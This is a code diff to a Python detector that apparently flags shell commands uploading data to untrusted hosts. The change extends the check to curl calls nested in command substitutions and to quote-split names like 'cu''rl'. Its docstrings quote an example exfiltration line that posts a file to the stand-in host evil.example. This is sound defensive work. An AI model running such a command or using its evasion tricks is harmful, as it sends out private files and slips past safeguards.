@@ -840,13 +840,25 @@ def _is_trusted_destination(argument: str, domains: tuple[str, ...]) -> bool:
 
 
 _SUBSTITUTION_OPEN = re.compile(r"`|[$<]\(")
+_SEGMENT_END = re.compile(r"[)`]")
 
 
-def _nests_downloader(arguments: str) -> bool:
-    """A downloader in a substitution among the arguments sends on its own, wherever the outer
-    one goes: `` curl -H "`curl -d @f https://evil.example/`" http://localhost/ ``."""
-    opened = _SUBSTITUTION_OPEN.search(arguments)
-    return bool(opened and _TRANSFER.search(arguments, opened.end()))
+def _nests_send(arguments: str, code: bool) -> bool:
+    """Whether a downloader in a substitution among the arguments sends, wherever the outer one
+    goes: `` curl -H "`curl -d @f https://evil.example/`" http://localhost/ ``. Read with quoting
+    dropped (`cu''rl`); each one's own text ends at a `)`, a backtick or the next downloader."""
+    probe = arguments.translate(_DROP_QUOTING)
+    opened = _SUBSTITUTION_OPEN.search(probe)
+    if not opened:
+        return False
+    found = list(_TRANSFER.finditer(probe, opened.end()))
+    for number, transfer in enumerate(found, 1):
+        limit = found[number].start() if number < len(found) else len(probe)
+        close = _SEGMENT_END.search(probe, transfer.end(), limit)
+        own = probe[transfer.end() : close.start() if close else limit]
+        if _SENDS_DATA[transfer.group("tool").lower()].search(own) or _expands(own, code):
+            return True
+    return False
 
 
 def _sends_only_to_trusted(arguments: str, tool: str, domains: tuple[str, ...]) -> bool:
@@ -1124,8 +1136,8 @@ def _outbound_uploads(text: str, domains: tuple[str, ...]) -> list[tuple[int, in
                 arguments = line[transfer.end() : reach]
                 if (
                     proxied
-                    or _nests_downloader(arguments)
                     or not _sends_only_to_trusted(arguments, tool, domains)
+                    or _nests_send(arguments, code)
                 ):
                     stop = max(stop, offset + reach)
                     hits.append((offset + transfer.start(), stop, line[transfer.start() : reach]))
